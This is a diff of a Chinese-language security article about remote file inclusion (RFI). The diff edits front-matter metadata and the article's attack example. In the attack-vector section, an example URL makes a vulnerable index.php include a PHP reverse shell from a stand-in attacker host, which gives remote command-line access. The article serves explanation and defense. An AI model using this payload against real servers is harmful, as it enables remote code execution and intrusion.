@@ -1,13 +1,13 @@
 ---
+id: rfi
 title: 远程文件包含 RFI 详解与防护实践
 date: 2026-05-07
 summary: 系统梳理RFI的漏洞原理、常见攻击方式、风险影响、测试关注点和工程防护手段。
 tags: 漏洞库, Web安全, 文件包含, RFI, 安全防护, 安全测试
-cover: app-teal
 readingTime: 14 分钟
-featured: false
+art: 26
+legacySlug: 安全研究-RFI-远程文件包含RFI详解与防护
 ---
-# 远程文件包含 RFI 详解与防护实践
 
 RFI 是 Web 安全测试和安全防护中常见的一类风险。它通常出现在应用处理用户输入、服务端资源、浏览器行为、数据库查询或系统边界时。本文将原有漏洞条目内容整合为一篇独立文章，覆盖漏洞原理、攻击方式、潜在影响、测试关注点和防护实践。
 
@@ -58,9 +58,9 @@ URL 直接取自 GET HTTP 请求，因此您可以包含模块 `http://server2.e
     http://example.com/index.php?module=http://server2.example.com/welcome.php
 
 #### 攻击向量
-攻击者操纵发送到 index.php 的 GET 请求，以包含一个 URL，其中包含配置为连接到攻击者控制的服务器的 [pentest monkey 反向 shell 脚本](https://github.com/pentestmonkey/php-reverse-shell)：
+攻击者操纵发送到 index.php 的 GET 请求，以包含一个 URL，其中包含配置为连接到攻击者控制的服务器的 [pentest monkey 反向 shell 脚本]([已省略外部脚本链接])：
 
-    http://example.com/index.php?module=http://attacker.example2.com/php-reverse-shell.php
+    http://example.com/index.php?module=http://attacker.example.org/php-reverse-shell.php
 
 结果，应用程序运行反向 shell 的代码（远程代码执行），允许攻击者远程访问服务器命令行。
 
